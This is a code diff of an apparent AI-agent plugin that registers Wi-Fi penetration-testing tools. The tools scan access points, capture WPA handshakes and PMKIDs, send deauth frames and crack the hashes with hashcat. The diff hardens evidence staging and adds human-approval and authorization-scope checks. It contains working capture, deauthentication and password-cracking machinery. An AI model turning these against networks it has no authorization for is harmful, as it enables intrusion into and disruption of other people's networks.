+        return cached['hashrate_hs']
+    hc = shlex.quote(hashcat_bin)
+    proc = _crack_exec(ctx, backend, f'{hc} -b -m 22000 --runtime=120 --quiet {hc_opts}', min(timeout, 240))
+    rate = _parse_hashrate(proc.stdout or '') if proc.returncode == 0 else None
+    if rate:
+        row = _bench.save(_state, identity, rate)
+        _benchmark_record.set({**row, 'cache_hit': False})
+    return rate
 
 
 def _advise_from_hints(hints):
@@ -1744,9 +2232,9 @@ def _advise_from_hints(hints):
 def _crack_input_digest(ctx, backend, capture):
     path = shlex.quote(capture)
     sha = 'shasum -a 256' if backend == 'mac' else 'sha256sum'
-    validate = """LC_ALL=C awk -F'[*]' 'NF == 9 && $1 == "WPA" && ($2 == "01" || $2 == "02") && length($3) == 32 && $3 !~ /[^[:xdigit:]]/ && length($4) == 12 && $4 !~ /[^[:xdigit:]]/ && length($5) == 12 && $5 !~ /[^[:xdigit:]]/ {found=1} END {exit !found}'"""
+    validate = """LC_ALL=C awk -F'[*]' 'NF == 9 && $1 == "WPA" && ($2 == "01" || $2 == "02") && length($3) == 32 && $3 !~ /[^[:xdigit:]]/ && length($4) == 12 && $4 !~ /[^[:xdigit:]]/ && length($5) == 12 && $5 !~ /[^[:xdigit:]]/ && length($6) <= 64 && length($6) % 2 == 0 && $6 !~ /[^[:xdigit:]]/ {found=1; next} NF {bad=1} END {exit !(found && !bad)}'"""
     result = _crack_exec(ctx, backend,
-                         f"test -s {path} && {validate} {path} && {sha} {path}", 30)
+                         f"test ! -L {path} && test -s {path} && {validate} {path} && {sha} {path}", 30)
     digest = (result.stdout or '').split()
     if result.returncode or not digest or not re.fullmatch('[0-9a-fA-F]{64}', digest[0]):
         raise ValueError('capture_22000 is missing, empty or invalid; no ready plan created')
@@ -1758,14 +2246,45 @@ def _verified_crack_input(ctx, backend, capture, is_local):
     if not capture.endswith('.22000'):
         raise ValueError('use verified capture_22000 from wifi_capture, not raw .cap/.pcapng; verify evidence before proposing a plan')
     if backend == 'mac' and not is_local:
-        directory = Path.home() / '.aunda' / 'evidence'
+        import fcntl
+        import tempfile
+        source_digest = _crack_input_digest(ctx, 'vm', capture)
+        directory = _state.directory('evidence')
         directory.mkdir(parents=True, exist_ok=True, mode=0o700)
-        staged = str(directory / (uuid.uuid4().hex + '.22000'))
-        ok, reason = _scp_from_vm(ctx, capture, staged)
-        if not ok:
-            raise ValueError('hash could not be staged from the VM: ' + str(reason))
-        capture = staged
-        os.chmod(capture, 0o600)
+        os.chmod(directory, 0o700)
+        staged = directory / (source_digest + '.22000')
+        lockfd = os.open(directory / (source_digest + '.lock'), os.O_CREAT | os.O_RDWR | os.O_NOFOLLOW, 0o600)
+        temporary = None
+        try:
+            try:
+                fcntl.flock(lockfd, fcntl.LOCK_EX | fcntl.LOCK_NB)
+            except BlockingIOError:
+                raise ValueError('Evidence transfer busy; retry advice when the current transfer finishes')
+            if staged.is_symlink():
+                raise ValueError('Refusing symlink evidence destination')
+            if staged.is_file():
+                if (_crack_input_digest(ctx, 'mac', str(staged)) != source_digest
+                        or _crack_input_digest(ctx, 'vm', capture) != source_digest):
+                    raise ValueError('Staged hash digest mismatch; evidence was changed')
+            else:
+                fd, temporary = tempfile.mkstemp(prefix='.transfer-', dir=directory)
+                os.close(fd)
+                ok, reason = _scp_from_vm(ctx, capture, temporary)
+                if not ok:
+                    raise ValueError('Hash transfer failed; check VM reachability and evidence path')
+                if (_crack_input_digest(ctx, 'mac', temporary) != source_digest
+                        or _crack_input_digest(ctx, 'vm', capture) != source_digest):
+                    raise ValueError('Source/destination SHA256 mismatch; obtain stable capture evidence before advice')
+                os.chmod(temporary, 0o600)
+                os.replace(temporary, staged)
+                temporary = None
+            os.chmod(staged, 0o400)
+            capture = str(staged)
+        finally:
+            if temporary:
+                Path(temporary).unlink(missing_ok=True)
+            os.close(lockfd)
+
     return capture, _crack_input_digest(ctx, backend, capture)
 
 
@@ -1784,7 +2303,12 @@ def wifi_crack(ctx, args, session_id="", **kwargs):
     if action == "advise":
         try:
             hashcat_bin, hc_opts, _wl, _rule = _crack_backend_setup(ctx, backend, args)
-            rec = _advise_from_hints(args.get("hints") or {})
+            remembered = _hints.load(_state, args['bssid']) if args.get('bssid') else {}
+            effective = _hints.merged(remembered, args.get('hints') or {}, args.get('clear_hints', []))
+            rec = _advise_from_hints(effective)
+            rec.update(remembered_hints=remembered, effective_hints=effective,
+                       hint_diff=_hints.diff(remembered, effective),
+                       hint_memory='Only previously confirmed facts are persisted; propose corrections with wifi_hints.')
             cap = (args.get("capture") or "").strip()
             if not cap:
                 return json.dumps({"error": "advise needs the verified capture path to bind the plan to its evidence"})
@@ -1793,6 +2317,13 @@ def wifi_crack(ctx, args, session_id="", **kwargs):
                 if not ok_vm:
                     return json.dumps({"error": f"Kali VM unreachable — {detail}"})
             cap, evidence_digest = _verified_crack_input(ctx, backend, cap, bool(args.get('capture_is_local')))
+            if args.get('bssid'):
+                mac = _hints.target(args['bssid']).replace(':', '')
+                check = _crack_exec(ctx, backend, "LC_ALL=C awk -F'[*]' 'NF && tolower($4) != " +
+                                    '\"' + mac + '\"' + " {bad=1} END {exit bad}' " + shlex.quote(cap), 30)
+                if check.returncode:
+                    raise ValueError('Hint BSSID does not match verified capture target')
+            _benchmark_record.set(None)
             rate = _backend_hashrate(ctx, backend, hashcat_bin, hc_opts)
             if not rate or rate <= 0:
                 return json.dumps({"error": "backend benchmark unavailable; no ready compute device/speed verified; do not start or install runtimes automatically",
@@ -1810,9 +2341,14 @@ def wifi_crack(ctx, args, session_id="", **kwargs):
             rec["coverage"] = ("partial within time budget" if budget and rec.get("keyspace", 0)
                                and rec["keyspace"] / rate > budget else "only the selected candidate plan; not proof of password strength")
             start = {k: args[k] for k in ("capture", "capture_is_local", "essid", "wordlist", "rule") if k in args}
-            start.update(capture=cap, capture_is_local=(backend == 'mac'), capture_sha256=evidence_digest)
+            start.update(capture=cap, capture_is_local=(backend == 'mac'), capture_sha256=evidence_digest,
+                         initial_wait=max(0, min(int(args.get('initial_wait', 0)), 120)))
             start.update({k: rec[k] for k in ("backend", "attack", "mask", "mask_charset", "phase_order", "words",
                                              "max_runtime", "phase_runtime") if k in rec})
+            measurement = _benchmark_record.get()
+            if measurement:
+                rec['benchmark'] = measurement
+                start['benchmark_key'] = _bench.key(measurement['identity'])
             rec["start_args"] = start
             rec["next"] = ("Show plan_id, remembered facts/unknowns, why, note, measured speed, eta and time budget. "
                            "Request the native confirmation menu with this plan_id. A submitted Start answer "
@@ -1850,17 +2386,11 @@ def wifi_crack(ctx, args, session_id="", **kwargs):
             ok_vm, detail = _vm_reachable(ctx)
             if not ok_vm:
                 return json.dumps({"error": f"Kali VM unreachable — {detail}", "run_id": run_id})
-        if action == "cancel":
-            jq = shlex.quote(jobdir)
-            # cross-platform: kill the process group (setsid case) AND the driver + its children
-            _crack_exec(ctx, backend,
-                        (f'PG=$(cat {jq}/pgid 2>/dev/null); if [ -n "$PG" ]; then kill -TERM -"$PG" 2>/dev/null; '
-                         f'pkill -TERM -P "$PG" 2>/dev/null; kill -TERM "$PG" 2>/dev/null; fi; '
-                         f'echo canceled > {jq}/state; echo CANCELED'), 30)
-            _audit(ctx, {"ts": time.time(), "run_id": run_id, "session_id": session_id,
-                         "event": "wifi_crack", "backend": backend, "status": "canceled"})
-            return json.dumps({"run_id": run_id, "backend": backend, "state": "canceled",
-                               "message": "Crack job signalled to stop."})
+        if action == 'cancel':
+            row = _state.read(_state.directory('jobs') / (run_id + '.json')) or {}
+            if row.get('session') != session_id or row.get('backend') != backend:
+                return json.dumps({'error': 'Crack ownership not verified', 'state': 'unknown'})
+            return json.dumps(_observe_owned_job(ctx, row, session_id, cancel=True))
         fields, keys, raw = _crack_read_status(ctx, jobdir, backend, hashcat_bin)
         return json.dumps({"run_id": run_id, "backend": backend, "state": fields.get("STATE") or "unknown",
                            "phase": fields.get("PHASE") or None, "alive": fields.get("ALIVE") == "yes",
@@ -1882,6 +2412,10 @@ def wifi_crack(ctx, args, session_id="", **kwargs):
         if args.get('capture_sha256') and _crack_input_digest(ctx, backend, cap) != args['capture_sha256']:
             raise ValueError('capture changed after advice; create and confirm a fresh plan before starting')
         hashcat_bin, hc_opts, wordlist, rule = _crack_backend_setup(ctx, backend, args)
+        if args.get('benchmark_key'):
+            identity = _benchmark_identity(ctx, backend, hashcat_bin, hc_opts)
+            if not identity or _bench.key(identity) != args['benchmark_key']:
+                raise ValueError('Backend/device/version/options changed after advice; confirm a fresh plan')
         # digit lengths: an explicit digit_len means just that length; otherwise auto tries 8-10.
         digit_lengths = [int(args["digit_len"])] if args.get("digit_len") is not None else _DEFAULT_DIGIT_LENGTHS
         attack = (args.get("attack") or "auto").strip().lower()
@@ -1910,27 +2444,15 @@ def wifi_crack(ctx, args, session_id="", **kwargs):
             return json.dumps({"error": f"no crack phases resolved for attack='{attack}'", "run_id": run_id})
 
         jobdir = _crack_jobdir(run_id, backend)
-        # The Mac backend cracks a LOCAL copy of the capture; fetch it out of the VM first (unless the
-        # caller says the path is already on the Mac). The VM backend uses the in-VM path as-is.
-        if backend == "mac" and not capture_is_local:
-            ok_vm, detail = _vm_reachable(ctx)
-            if not ok_vm:
-                return json.dumps({"error": f"Kali VM unreachable (needed to copy the capture to the Mac) — {detail}",
-                                   "run_id": run_id})
-            local_cap = f"{jobdir}/{os.path.basename(cap) or 'capture'}"
-            ok_cp, why = _scp_from_vm(ctx, cap, local_cap)
-            if not ok_cp:
-                return json.dumps({"error": f"could not copy the capture from the VM to the Mac: {why}",
-                                   "run_id": run_id})
-            cap = local_cap
-        elif backend == "vm":
-            ok_vm, detail = _vm_reachable(ctx)
-            if not ok_vm:
-                return json.dumps({"error": f"Kali VM unreachable — not run. {detail}", "run_id": run_id})
+        # Advice and start share the same verified immutable staging path.
+        cap, digest = _verified_crack_input(ctx, backend, cap, capture_is_local)
+        if args.get('capture_sha256') and digest != args['capture_sha256']:
+            raise ValueError('capture changed after advice; confirm fresh advice')
 
         seed_words = (_essid_seed_words(essid) + extra_words) if any(n == "essid_seed" for n, _ in plan) else None
         launch = _crack_launch_script(jobdir, cap, max_runtime, phase_runtime, plan, seed_words,
                                       hashcat_bin, hc_opts)
+        _progress.record(globals(), ctx, args, session_id, {'run_id': run_id, 'event': 'wifi_crack', 'backend': backend, 'state': 'launching'})
         proc = _crack_exec(ctx, backend, launch, 60)
         if "STARTED" not in (proc.stdout or ""):
             return json.dumps({"error": f"could not launch the crack job on backend '{backend}'.",
@@ -2073,7 +2595,37 @@ def wifi_locate(ctx, args, session_id="", **kwargs):
 
 # ---- registration --------------------------------------------------------------------------
 
+
+def _registered_job(ctx, handler, args, session_id='', **kwargs):
+    result = json.loads(handler(ctx, args, session_id=session_id, **kwargs))
+    if result.get('status') == 'choice_required':
+        return json.dumps(result)
+    if result.get('run_id'):
+        result.setdefault('event', handler.__name__)
+    if handler is wifi_capture and result.get('hash22000_ready') and result.get('state') == 'finished':
+        meta = _cap_meta_load(result['run_id']) or {}
+        if meta.get('stage_backend') == 'mac':
+            try:
+                path, digest = _verified_crack_input(ctx, 'mac', result['capture_22000'], False)
+                result['staging'] = {'status': 'verified', 'path': path, 'sha256': digest, 'backend': 'mac'}
+            except (ValueError, OSError) as exc:
+                result['staging'] = {'status': 'failed', 'error': str(exc)}
+    _progress.record(globals(), ctx, args, session_id, result)
+    return json.dumps(result, ensure_ascii=False)
+
+
 def register(ctx):
+    ctx.register_tool(name='wifi_progress', toolset='aunda', schema=_progress.SCHEMA,
+                      handler=lambda args, **kw: wifi_progress(ctx, args, **kw))
+    ctx.register_tool(name='wifi_hints', toolset='aunda', schema={'name': 'wifi_hints',
+        'description': 'Read confirmed per-BSSID hints, or propose corrections/clearing for native confirmation. Never send a full password.',
+        'parameters': {'type': 'object', 'properties': {
+            'action': {'type': 'string', 'enum': ['read', 'propose', 'save']}, 'bssid': {'type': 'string'},
+            'hints': {'type': 'object'}, 'clear': {'type': 'array', 'items': {'type': 'string'}},
+            'expected': {'type': 'object'}}, 'required': ['bssid'], 'additionalProperties': False}},
+        handler=lambda args, **kw: wifi_hints(ctx, args, **kw))
+    ctx.register_tool(name="wifi_assess", toolset="aunda", schema=_assess.SCHEMA,
+                      handler=lambda args, **kw: wifi_assess(ctx, args, **kw))
     ctx.register_tool(name="wifi_mitm", toolset="aunda", schema=_mitm.SCHEMA,
                       handler=lambda args, **kw: wifi_mitm(ctx, args, **kw))
     ctx.register_tool(
@@ -2109,26 +2661,28 @@ def register(ctx):
     ctx.register_tool(
         name="wifi_scope", toolset="aunda",
         schema={"name": "wifi_scope",
-                "description": "Manage the AUTHORIZED wireless-target allowlist (~/.aunda/wifi-scope): 'status' lists it, 'add'/'remove' a target (an ESSID or a BSSID AA:BB:CC:DD:EE:FF), 'clear' empties it. wifi_capture refuses any AP that is not in this list, and an EMPTY list authorizes nothing (fail-closed). 'add' GRANTS authorization and so needs fresh human approval every time — the model cannot self-authorize a target; if the human declines, it is not added. Put only networks you own or have written authorization to test.",
+                "description": "Manage the AUTHORIZED wireless-target allowlist (~/.aunda/wifi-scope): 'prefill' binds a scan_id/target to a fresh native authorization plan; 'status' lists it, 'add'/'remove' a target (an ESSID or a BSSID AA:BB:CC:DD:EE:FF), 'clear' empties it. wifi_capture refuses any AP that is not in this list, and an EMPTY list authorizes nothing (fail-closed). 'add' GRANTS authorization and so needs fresh human approval every time — the model cannot self-authorize a target; if the human declines, it is not added. Put only networks you own or have written authorization to test.",
                 "parameters": {"type": "object", "properties": {
-                    "action": {"type": "string", "enum": ["status", "add", "remove", "clear"], "default": "status"},
-                    "target": {"type": "string", "description": "ESSID or BSSID (required for add/remove)"}},
+                    "action": {"type": "string", "enum": ["status", "add", "remove", "clear", "prefill"], "default": "status"},
+                    "target": {"type": "string", "description": "ESSID or BSSID (required for add/remove)"},
+                    "scan_id": {"type": "string"}},
                     "additionalProperties": False}},
         handler=lambda args, **kw: wifi_scope(ctx, args, **kw))
     ctx.register_tool(
         name="wifi_scan", toolset="aunda",
         schema={"name": "wifi_scan",
-                "description": "Scan the air and return nearby Wi-Fi access points as a PICKABLE list, so the operator never has to hand-type an ESSID or BSSID (and you never trust a typed 'Name:MAC'). Use this FIRST when the user wants to pick a target by name: run wifi_scan, show the returned `options` to the user as a choice (e.g. 'Which one? Jpn_5.G / Jpn_2.4G / Japan'), and on their pick call wifi_scope(action='add', target=<the chosen essid or bssid>) — which asks them to confirm they are authorized — then wifi_capture with that BSSID. Passive discovery only (no target, no deauth), so it needs no approval; it is audited. Each option has essid (or '(hidden)'), bssid, channel, power (dBm, nearer 0 = closer; list is strongest-first), privacy, and in_scope (already authorized?). A hidden-ESSID AP is still selectable by its bssid.",
+                "description": "Discover nearby APs on the human-selected device. FIRST ask native clarify with question ต้องการสแกนด้วยอุปกรณ์ใด? and choices Mac / VM; wait for the actual response. Pass the matching device. No automatic switch. Mac/CoreWLAN and VM managed discovery may transmit probes. Results grant neither scope nor capture readiness. Show every returned AP for human selection; authorize the chosen BSSID with wifi_scope before capture.",
                 "parameters": {"type": "object", "properties": {
-                    "duration": {"type": "integer", "minimum": 10, "maximum": 60, "default": 15, "description": "seconds to scan (longer = catches more/weaker APs)"}},
-                    "additionalProperties": False}},
-        handler=lambda args, **kw: wifi_scan(ctx, args, **kw))
+                    "device": {"type": "string", "enum": ["mac", "vm"]},
+                    "duration": {"type": "integer", "minimum": 10, "maximum": 60, "default": 15}},
+                    "required": ["device"], "additionalProperties": False}},
+        handler=lambda args, **kw: _registered_job(ctx, wifi_scan, args, **kw))
     ctx.register_tool(
         name="wifi_capture", toolset="aunda",
         schema={"name": "wifi_capture",
-                "description": "Capture a WPA/WPA2 handshake or PMKID from an AUTHORIZED access point, in the Parallels Kali VM over the passed-through USB adapter. The target BSSID (or ESSID) MUST be in wifi-scope or it is refused; every run needs human approval on the Mac and is audited. Enables monitor mode, auto-detects the channel if omitted, captures for `duration` seconds (bounded, self-terminating), then restores the adapter. `deauth` (default false) sends a few deauth frames to speed the handshake and ALWAYS requires fresh approval — use only against an AP you are authorized to disrupt. Returns whether a handshake/PMKID was captured and the VM-side file paths for wifi_crack. It first probes to confirm the BSSID is actually on air: if the address is not seen it returns an error with `bssid_seen_on_air=false` (verify the SSID→BSSID mapping with a scan — do NOT retry with deauth), and it reports the `observed_essid` the BSSID really broadcasts so you can tell a name from an address. If you pass `essid` and no valid `bssid`, it SCANS and resolves the ESSID to its real BSSID + channel itself (the right way — never hand-type a MAC); if the ESSID maps to several BSSIDs (e.g. 2.4/5 GHz radios) it returns them under `resolved` and you pick one.",
+                "description": "FIRST call action=plan with exact scoped BSSID and security classification, show the returned plan and obtain native clarification confirmation. Start only exact start_args. Capture a WPA/WPA2 handshake or PMKID from an AUTHORIZED access point, in the Parallels Kali VM over the passed-through USB adapter. The target BSSID (or ESSID) MUST be in wifi-scope or it is refused; every run needs human approval on the Mac and is audited. Enables monitor mode, auto-detects the channel if omitted, captures for `duration` seconds (bounded, self-terminating), then restores the adapter. `deauth` (default false) sends a few deauth frames to speed the handshake and ALWAYS requires fresh approval — use only against an AP you are authorized to disrupt. Returns whether a handshake/PMKID was captured and the VM-side file paths for wifi_crack. It first probes to confirm the BSSID is actually on air: if the address is not seen it returns an error with `bssid_seen_on_air=false` (verify the SSID→BSSID mapping with a scan — do NOT retry with deauth), and it reports the `observed_essid` the BSSID really broadcasts so you can tell a name from an address. If you pass `essid` and no valid `bssid`, it SCANS and resolves the ESSID to its real BSSID + channel itself (the right way — never hand-type a MAC); if the ESSID maps to several BSSIDs (e.g. 2.4/5 GHz radios) it returns them under `resolved` and you pick one.",
                 "parameters": {"type": "object", "properties": {
-                    "action": {"type": "string", "enum": ["start", "status", "cancel"], "default": "start", "description": "start a capture (default) | poll it | stop it. Capture runs DETACHED in the VM so it never stalls the gateway; action='start' returns a run_id (and a fast result if it finishes within initial_wait), then poll with action='status'"},
+                    "action": {"type": "string", "enum": ["start", "status", "cancel", "plan"], "default": "start", "description": "start a capture (default) | poll it | stop it. Capture runs DETACHED in the VM so it never stalls the gateway; action='start' returns a run_id (and a fast result if it finishes within initial_wait), then poll with action='status'"},
                     "run_id": {"type": "string", "description": "the id from action='start' (required for status/cancel)"},
                     "initial_wait": {"type": "integer", "minimum": 0, "maximum": 120, "default": 20, "description": "seconds to wait in the start call for a fast finish before returning 'capturing'"},
                     "method": {"type": "string", "enum": ["handshake", "pmkid"], "default": "handshake", "description": "handshake observes a WPA2-PSK client connection/reconnect. pmkid makes bounded active requests without a pre-existing client; requires backend controls to disable disassociation/rogue-client responses and a valid exact-target BPF filter. Support depends on AP/security; PMF alone does not determine PMKID availability. A connected adapter, unsupported backend or missing filter stops the job. Agree on the method before starting; never escalate automatically."},
@@ -2137,9 +2691,11 @@ def register(ctx):
                     "channel": {"type": "integer", "description": "AP channel; omit to auto-detect"},
                     "duration": {"type": "integer", "minimum": 15, "maximum": 600, "default": 90, "description": "capture seconds"},
                     "deauth": {"type": "boolean", "default": False, "description": "handshake method only: send deauth frames to force a connected client to reconnect (disruptive; needs fresh approval)"},
-                    "client": {"type": "string", "description": "optional specific client MAC to deauth (default: broadcast)"}},
+                    "client": {"type": "string", "description": "optional specific client MAC to deauth (default: broadcast)"},
+                    "plan_id": {"type": "string"}, "security": {"type": "string", "enum": ['unknown', 'wpa2_psk', 'mixed', 'sae_only', 'enterprise']},
+                    "stage_backend": {"type": "string", "enum": ['mac']}},
                     "additionalProperties": False}},
-        handler=lambda args, **kw: wifi_capture(ctx, args, **kw))
+        handler=lambda args, **kw: _registered_job(ctx, wifi_capture, args, **kw))
     ctx.register_tool(
         name="wifi_crack", toolset="aunda",
         schema={"name": "wifi_crack",
@@ -2156,6 +2712,9 @@ def register(ctx):
                     "run_id": {"type": "string", "description": "the id from action='start' (required for status/cancel)"},
                     "capture": {"type": "string", "description": "path to the .cap or .22000 (from wifi_capture); a VM path for backend='vm' (and for 'mac', copied out of the VM unless capture_is_local). Required for start"},
                     "capture_is_local": {"type": "boolean", "default": False, "description": "backend='mac' only: the capture path is already on the Mac, so do not copy it from the VM"},
+                    "bssid": {"type": "string", "description": "Exact target for confirmed hint memory"},
+                    "clear_hints": {"type": "array", "items": {"type": "string"}},
+                    "benchmark_key": {"type": "string", "description": "Exact measured backend identity from advice"},
                     "capture_sha256": {"type": "string", "description": "Evidence fingerprint returned by advise. Preserve exactly in start_args; changed evidence requires fresh advice and confirmation."},
                     "attack": {"type": "string", "enum": ["auto", "wordlist", "rules", "mask", "combinator"], "default": "auto", "description": "auto staged plan | single mode"},
                     "essid": {"type": "string", "description": "the target network name — seeds the auto 'essid_seed' phase (base words from the name, mutated by rules). Optional; that phase is skipped if omitted"},
@@ -2171,7 +2730,7 @@ def register(ctx):
                     "initial_wait": {"type": "integer", "minimum": 0, "maximum": 120, "default": 15, "description": "seconds to wait in the start call to catch an instant hit before returning 'running'"}},
                     "required": [],
                     "additionalProperties": False}},
-        handler=lambda args, **kw: wifi_crack(ctx, args, **kw))
+        handler=lambda args, **kw: _registered_job(ctx, wifi_crack, args, **kw))
     ctx.register_tool(
         name="wifi_locate", toolset="aunda",
         schema={"name": "wifi_locate",
